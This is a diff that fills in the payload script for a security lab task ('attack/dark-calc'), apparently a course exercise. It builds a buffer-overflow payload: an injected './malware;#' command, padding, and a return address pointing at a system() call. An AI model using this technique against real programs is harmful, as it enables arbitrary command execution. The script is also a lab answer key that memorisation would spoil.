@@ -1,10 +1,14 @@
 #!/usr/bin/env python3
-"""Task 1: build the payload for attack/dark-calc.
-
-TODO: replace the empty payload with the bytes required by the lab.
-"""
+import struct
 import sys
 
-payload = b""
+command = b'./malware;#'
+padding = b'A' * (0x18 - len(command))
+
+# 跳转到 eval 中调用 system(command_buf) 的位置
+return_addr = struct.pack('<Q', 0x401a70)
+
+payload = command + padding + return_addr
 
 sys.stdout.buffer.write(payload)
+
